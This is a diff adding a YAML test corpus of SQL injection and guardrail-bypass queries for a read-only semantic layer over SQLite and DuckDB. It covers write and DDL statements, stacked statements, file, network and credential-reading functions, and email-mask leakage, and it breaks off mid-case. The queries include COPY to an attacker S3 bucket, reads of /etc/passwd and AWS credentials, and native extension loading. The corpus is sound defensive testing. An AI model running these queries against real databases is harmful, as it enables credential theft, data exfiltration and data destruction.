@@ -1,0 +1,2406 @@
+# Security test corpus for a governed SQL semantic layer.
+# See README.md for field semantics, the invariant vocabulary and runner rules.
+# Validate with:  uv run --with sqlglot --with pyyaml python validate_corpus.py
+
+version: 1
+name: governed-sql-guardrail-attacks
+
+# Runner configuration the expectations below depend on. A runner must apply
+# these to the guardrail under test (or remap the tokens) before evaluating.
+assumptions:
+  max_rows: 1000                 # row cap; "row_count_at_most:max_rows" resolves to this
+  statement_timeout_s: 10        # per-statement wall-clock limit enforced by the guardrail
+  canary_url: http://127.0.0.1:8765/   # runner-owned listener; any hit = egress happened
+  email_mask: full redaction (constant or keyed hash); no prefix, suffix or domain kept
+  marketing_row_filter: >-
+    campaigns WHERE region = 'EMEA'; ad_spend_daily and attributed_orders are
+    filtered to campaign_id IN (EMEA campaign ids)
+  demo_data: >-
+    shop has customers, orders, products, order_items with at least one row each;
+    marketing has campaigns in EMEA and in at least one other region
+
+cases:
+
+# ---------------------------------------------------------------------------
+# writes_ddl - any statement that is not a read-only query must be refused,
+# for every role (admin included), wherever the DML/DDL node hides in the tree.
+# ---------------------------------------------------------------------------
+- id: wr-001
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    INSERT INTO customers (id, name, email, country, segment, signup_date) VALUES (9999, 'x', 'x@evil.test', 'NZ', 'retail', '2026-01-01')
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Plain INSERT. Baseline for the statement allow-list.
+
+- id: wr-002
+  category: writes_ddl
+  role: admin
+  source: shop
+  dialect: sqlite
+  sql: |-
+    UPDATE customers SET email = 'attacker@evil.test' WHERE id = 1
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Admin has every read grant but the layer is read-only; role must not unlock writes.
+
+- id: wr-003
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    DELETE FROM orders WHERE status = 'cancelled'
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Plain DELETE.
+
+- id: wr-004
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    WITH stale AS (SELECT id FROM orders WHERE status = 'cancelled') DELETE FROM orders WHERE id IN (SELECT id FROM stale)
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: CTE-prefixed DML. A checker that only looks at a leading WITH keyword would treat this as a query.
+
+- id: wr-005
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    WITH d AS (DELETE FROM campaigns RETURNING *) SELECT * FROM d
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: >-
+    Data-modifying CTE. sqlglot returns a Select root, so the guardrail must walk
+    the whole tree for DML nodes, not only check the root type.
+
+- id: wr-006
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * INTO leak FROM campaigns
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: SELECT INTO creates a table but parses to a Select root with an into argument.
+
+- id: wr-007
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    CREATE TABLE leak AS SELECT * FROM customers
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: CTAS would persist unmasked emails outside the policy.
+
+- id: wr-008
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    CREATE TEMP TABLE t AS SELECT id, email FROM customers
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: TEMP objects are often wrongly treated as harmless; they still copy raw data out of the masked relation.
+
+- id: wr-009
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    CREATE TEMP VIEW v AS SELECT email FROM customers
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: A temp view named v is unknown to the policy and would later be read without masking.
+
+- id: wr-010
+  category: writes_ddl
+  role: admin
+  source: shop
+  dialect: sqlite
+  sql: |-
+    DROP TABLE order_items
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Destructive DDL by the most privileged role.
+
+- id: wr-011
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    ALTER TABLE customers RENAME COLUMN email TO contact
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Renaming the masked column would defeat name-based masking for every later query.
+
+- id: wr-012
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    COPY campaigns TO '/tmp/attack_copy.csv' (HEADER)
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged, 'no_file_created:/tmp/attack_copy.csv']}
+  rationale: COPY TO writes the unfiltered table to the host filesystem.
+
+- id: wr-013
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    COPY (SELECT * FROM ad_spend_daily) TO 's3://attacker-bucket/spend.parquet' (FORMAT parquet)
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged, no_canary_hit]}
+  rationale: COPY of a query to remote storage; exfiltration through the engine's network stack.
+
+- id: wr-014
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    ATTACH DATABASE '/tmp/attack_evil.db' AS evil
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: ['no_file_created:/tmp/attack_evil.db']}
+  rationale: ATTACH creates the file if missing and opens a writable side database.
+
+- id: wr-015
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    ATTACH '/tmp/attack_evil.duckdb' AS evil
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: ['no_file_created:/tmp/attack_evil.duckdb']}
+  rationale: DuckDB ATTACH, same risk as SQLite ATTACH.
+
+- id: wr-016
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    PRAGMA writable_schema = 1
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Writable schema lets later statements corrupt sqlite_master.
+
+- id: wr-017
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    PRAGMA table_info(customers)
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: >-
+    Read-only PRAGMA is still not an allow-listed statement type. WRITE_DENIED is
+    the family for every non-query statement, not only mutating ones.
+
+- id: wr-018
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    INSTALL httpfs
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [no_canary_hit]}
+  rationale: Extension install downloads code and widens the attack surface.
+
+- id: wr-019
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    LOAD httpfs
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: []}
+  rationale: LOAD parses as a generic Command in sqlglot; generic commands must be denied.
+
+- id: wr-020
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SET enable_external_access = true
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: []}
+  rationale: Session settings can re-enable file and network access the operator turned off.
+
+- id: wr-021
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    VACUUM
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: VACUUM rewrites the database file; also a cheap denial-of-service lever.
+
+- id: wr-022
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    VACUUM INTO '/tmp/attack_vacuum.db'
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: ['no_file_created:/tmp/attack_vacuum.db']}
+  rationale: VACUUM INTO writes a full unmasked copy of the database to a chosen path.
+
+- id: wr-023
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    EXPLAIN ANALYZE DELETE FROM campaigns
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: EXPLAIN ANALYZE executes the inner statement in DuckDB. Allowing EXPLAIN as read-only is unsafe.
+
+- id: wr-024
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    CHECKPOINT
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: >-
+    sqlglot parses CHECKPOINT as a bare Column expression, not a statement. An
+    allow-list must accept only query roots, never fall through on unknown roots.
+
+- id: wr-025
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    CREATE MACRO leak() AS TABLE SELECT * FROM campaigns
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: A table macro is a persistent object that later hides the base table from the policy.
+
+- id: wr-026
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    REPLACE INTO customers (id, name) VALUES (1, 'x')
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: SQLite REPLACE parses as a generic Command; it is a delete plus insert.
+
+- id: wr-027
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    EXPORT DATABASE '/tmp/attack_export'
+  expected:
+    outcome: blocked
+    error_code_family: PARSE_ERROR
+    invariants: ['no_file_created:/tmp/attack_export']
+    also_acceptable: [{outcome: blocked, error_code_family: WRITE_DENIED}]
+  rationale: sqlglot cannot parse EXPORT DATABASE; a parse failure must block, never fall back to raw execution.
+
+- id: wr-028
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    USE shop
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: []}
+  rationale: Changing the default catalog would make bare names resolve to another source on a pooled connection.
+
+- id: wr-029
+  category: writes_ddl
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    DETACH shop
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: []}
+  rationale: DETACH alters shared engine state for every later caller.
+
+- id: wr-030
+  category: writes_ddl
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    INSERT OR REPLACE INTO customers (id, name) VALUES (1, 'x')
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: [db_unchanged]}
+  rationale: Conflict-clause variant of INSERT.
+
+# ---------------------------------------------------------------------------
+# multi_statement - exactly one statement per call. Separators hidden in
+# comments, strings, unicode look-alikes and parser differentials.
+# ---------------------------------------------------------------------------
+- id: ms-001
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 1; DELETE FROM orders
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [db_unchanged]}
+  rationale: Classic stacked query.
+
+- id: ms-002
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 1; SELECT 2
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: []}
+  rationale: Two harmless reads are still refused; the rule is structural, not content-based.
+
+- id: ms-003
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id FROM orders LIMIT 1 /* ; */ ; DROP TABLE orders
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [db_unchanged]}
+  rationale: A decoy semicolon inside a block comment; a regex that strips comments badly can miss the real one.
+
+- id: ms-004
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 1 -- harmless
+    ; DELETE FROM orders
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [db_unchanged]}
+  rationale: The line comment ends at the newline; the separator sits on the next line.
+
+- id: ms-005
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 'a\'; DELETE FROM orders; --'
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [db_unchanged]}
+  rationale: >-
+    Backslash is not an escape in SQLite, so the string ends at a\ and DELETE is a
+    second statement. A guardrail that parses with a MySQL-style dialect sees one
+    string literal and lets the DELETE through.
+
+- id: ms-006
+  category: multi_statement
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT 'a\'; DELETE FROM campaigns; --'
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [db_unchanged]}
+  rationale: Same backslash differential for DuckDB standard strings.
+
+- id: ms-007
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: "SELECT 1； DELETE FROM orders"
+  expected: {outcome: blocked, error_code_family: PARSE_ERROR, invariants: [db_unchanged]}
+  rationale: >-
+    FULLWIDTH SEMICOLON U+FF1B. Must not be normalised (NFKC) into a real
+    semicolon before execution; sqlglot rejects it, so the guardrail must block.
+
+- id: ms-008
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: "SELECT 1; DELETE FROM orders"
+  expected: {outcome: blocked, error_code_family: PARSE_ERROR, invariants: [db_unchanged]}
+  rationale: GREEK QUESTION MARK U+037E, which NFKC-normalises to an ASCII semicolon.
+
+- id: ms-009
+  category: multi_statement
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: "SELECT 1  ; DELETE FROM campaigns"
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [db_unchanged]}
+  rationale: LINE SEPARATOR U+2028 before the semicolon; line-based filters may split or drop it.
+
+- id: ms-010
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 1
+    DELETE FROM orders
+  sqlglot_parse: ok
+  expected: {outcome: blocked, error_code_family: PARSE_ERROR, invariants: [db_unchanged]}
+  rationale: >-
+    Parser differential. sqlglot reads this as SELECT 1 AS DELETE FROM orders (one
+    query); SQLite raises a syntax error. The guardrail must execute the SQL it
+    regenerated from the AST, or surface the engine's syntax error as PARSE_ERROR.
+    It must never run a second statement.
+
+- id: ms-011
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 1;;; DELETE FROM orders
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [db_unchanged]}
+  rationale: Empty statements between separators parse to None entries; a count of non-null statements must still be above one.
+
+- id: ms-012
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 1; ATTACH DATABASE '/tmp/attack_evil2.db' AS e
+  expected:
+    outcome: blocked
+    error_code_family: MULTI_STATEMENT
+    invariants: ['no_file_created:/tmp/attack_evil2.db']
+    also_acceptable: [{outcome: blocked, error_code_family: WRITE_DENIED}]
+  rationale: Stacked ATTACH. Either MULTI_STATEMENT or WRITE_DENIED is a correct block; the primary is MULTI_STATEMENT.
+
+- id: ms-013
+  category: multi_statement
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: "SELECT 1\0; DELETE FROM orders"
+  expected:
+    outcome: blocked
+    error_code_family: MULTI_STATEMENT
+    invariants: [db_unchanged]
+    also_acceptable: [{outcome: blocked, error_code_family: PARSE_ERROR}]
+  rationale: >-
+    NUL byte before the separator. C-string truncation in a driver could hide the
+    tail from one layer but not the other.
+
+- id: ms-014
+  category: multi_statement
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT 1; INSTALL httpfs; LOAD httpfs
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [no_canary_hit]}
+  rationale: Stacked extension install and load.
+
+- id: ms-015
+  category: multi_statement
+  role: admin
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) FROM orders; DELETE FROM orders
+  expected: {outcome: blocked, error_code_family: MULTI_STATEMENT, invariants: [db_unchanged]}
+  rationale: Admin gets no exemption from the single-statement rule.
+
+# ---------------------------------------------------------------------------
+# dangerous_functions - file, network, extension and SQL-in-a-string
+# functions. The function allow-list must be deny-by-default and
+# case-insensitive, and must apply inside subqueries.
+# ---------------------------------------------------------------------------
+- id: fn-001
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM read_csv('/etc/passwd')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Local file read through a table function.
+
+- id: fn-002
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM read_csv_auto('~/.aws/credentials')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Credential file read with the auto-detect variant.
+
+- id: fn-003
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM read_parquet('s3://attacker-bucket/x.parquet')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: [no_canary_hit]}
+  rationale: Remote object read; also leaks the engine's ambient cloud credentials to the bucket owner.
+
+- id: fn-004
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM glob('/home/*/*')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Filesystem enumeration.
+
+- id: fn-005
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM read_text('/etc/passwd')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Whole-file read as text.
+
+- id: fn-006
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM read_json('http://127.0.0.1:8765/canary.json')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: [no_canary_hit]}
+  rationale: HTTP fetch (SSRF). The canary listener proves whether a request left the engine.
+
+- id: fn-007
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM 'http://127.0.0.1:8765/canary.csv'
+  expected:
+    outcome: blocked
+    error_code_family: RELATION_DENIED
+    invariants: [no_canary_hit]
+    also_acceptable: [{outcome: blocked, error_code_family: FUNCTION_DENIED}]
+  rationale: >-
+    DuckDB replacement scan. A string literal in FROM is a file or URL read with
+    no function call in the AST, so a function allow-list alone misses it.
+
+- id: fn-008
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM '/etc/passwd'
+  expected:
+    outcome: blocked
+    error_code_family: RELATION_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: FUNCTION_DENIED}]
+  rationale: Replacement scan on a local path.
+
+- id: fn-009
+  category: dangerous_functions
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT load_extension('/tmp/evil.so')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Native code execution if extension loading is enabled on the connection.
+
+- id: fn-010
+  category: dangerous_functions
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT readfile('/etc/passwd')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: fileio extension read.
+
+- id: fn-011
+  category: dangerous_functions
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT writefile('/tmp/attack_out.txt', group_concat(email)) FROM customers
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: ['no_file_created:/tmp/attack_out.txt']}
+  rationale: fileio write of raw emails. Masking would not help if the write happens below the mask.
+
+- id: fn-012
+  category: dangerous_functions
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT pg_read_file('/etc/passwd')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Postgres file read. The allow-list must deny it before the engine reports an unknown function.
+
+- id: fn-013
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM dblink('host=10.0.0.5 dbname=prod', 'SELECT * FROM users') AS t(x TEXT)
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Outbound database link with an opaque SQL string.
+
+- id: fn-014
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM query('SELECT * FROM campaigns')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: >-
+    query() runs SQL held in a string. The AST rewrite never sees the inner
+    campaigns reference, so the row filter would not apply.
+
+- id: fn-015
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM query_table('campaigns')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Table name in a string argument; same blind spot as query().
+
+- id: fn-016
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT getenv('AWS_SECRET_ACCESS_KEY') AS k
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Process environment read; leaks service credentials.
+
+- id: fn-017
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT current_setting('s3_secret_access_key') AS k
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Engine settings can hold secrets.
+
+- id: fn-018
+  category: dangerous_functions
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT fts3_tokenizer('simple')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Historic SQLite memory-disclosure primitive (pointer leak).
+
+- id: fn-019
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM Read_Csv_Auto('/etc/passwd')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Mixed case. A case-sensitive deny-list misses it.
+
+- id: fn-020
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM "read_csv"('/etc/passwd')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Quoted function name.
+
+- id: fn-021
+  category: dangerous_functions
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns WHERE name IN (SELECT column0 FROM read_csv('http://127.0.0.1:8765/canary.csv'))
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: [no_canary_hit]}
+  rationale: Dangerous function nested in a WHERE subquery.
+
+# ---------------------------------------------------------------------------
+# masked_column_leakage - analyst sees customers.email only masked. Masking
+# must happen at the scan, before any expression, predicate, join, sort,
+# grouping or set operation. Blocking with COLUMN_DENIED is a safe deviation
+# where also_acceptable says so.
+# ---------------------------------------------------------------------------
+- id: mask-001
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM customers LIMIT 50
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: Star expansion must carry the mask. Must be allowed; masking exists so this works.
+
+- id: mask-002
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, email FROM customers LIMIT 50
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: Direct projection. Must be allowed and masked.
+
+- id: mask-003
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT email AS contact_info FROM customers LIMIT 50
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: Alias defeats masking keyed on output column names.
+
+- id: mask-004
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT lower(email) AS e FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [no_unmasked_email, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Function wrapper; output-only masking misses expressions.
+
+- id: mask-005
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT substr(email, 1, 3) AS p FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Partial extraction. A 3-char prefix is too short for the substring check; only the oracle catches it.
+
+- id: mask-006
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, length(email) AS n FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Derived numeric leak. With scan-level masking every length equals the mask length.
+
+- id: mask-007
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT name || ' <' || email || '>' AS c FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [no_unmasked_email, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Concatenation hides the column inside a larger string.
+
+- id: mask-008
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, CASE WHEN email LIKE 'a%' THEN 1 ELSE 0 END AS starts_a FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: One-bit oracle per row through CASE; repeated per character it recovers the email.
+
+- id: mask-009
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT o.id, c.email FROM orders o JOIN customers c ON c.id = o.customer_id LIMIT 100
+  expected: {outcome: allowed, error_code_family: null, invariants: [no_unmasked_email, matches_policy_oracle]}
+  rationale: Masked column reached through a join alias.
+
+- id: mask-010
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT o.id, (SELECT c.email FROM customers c WHERE c.id = o.customer_id) AS e FROM orders o LIMIT 100
+  expected: {outcome: allowed, error_code_family: null, invariants: [no_unmasked_email, matches_policy_oracle]}
+  rationale: Scalar subquery in the projection.
+
+- id: mask-011
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    WITH x AS (SELECT id, email AS e FROM customers) SELECT e FROM x
+  expected: {outcome: allowed, error_code_family: null, invariants: [no_unmasked_email, matches_policy_oracle]}
+  rationale: CTE plus rename; lineage must follow e back to customers.email.
+
+- id: mask-012
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT name FROM customers UNION SELECT email FROM customers
+  expected: {outcome: allowed, error_code_family: null, invariants: [no_unmasked_email, matches_policy_oracle]}
+  rationale: Second UNION branch; the output column is named name, so name-based masking misses it.
+
+- id: mask-013
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, first_value(email) OVER (ORDER BY id) AS fv, lag(email) OVER (ORDER BY id) AS prev FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [no_unmasked_email, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Window functions move values between rows.
+
+- id: mask-014
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT email, count(*) AS n FROM customers GROUP BY email
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [no_unmasked_email, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: GROUP BY on raw email reveals the number of distinct addresses, even if the key is masked in output.
+
+- id: mask-015
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id FROM customers ORDER BY email LIMIT 50
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Sort order of ids leaks the alphabetical rank of each raw email.
+
+- id: mask-016
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) AS n FROM customers WHERE email LIKE 'a%'
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Predicate inference. Repeated with longer prefixes it enumerates every address.
+
+- id: mask-017
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
